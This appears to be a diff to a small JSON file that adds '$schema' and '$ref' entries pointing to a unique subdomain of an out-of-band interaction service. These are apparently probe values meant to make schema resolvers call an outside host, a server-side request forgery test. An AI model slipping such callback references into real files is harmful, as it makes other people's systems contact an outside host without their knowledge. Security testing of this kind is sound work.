@@ -1,3 +1,5 @@
 {
-  "a": 1
+  "a": 1,
+  "$schema": "https://jsonschema.joxxs8539wv5xk7a6f885z0ids05lwo3t.oast.fun/s.json",
+  "$ref": "https://json.joxxs8539wv5xk7a6f885z0ids05lwo3t.oast.fun/s.json#/defs/x"
 }
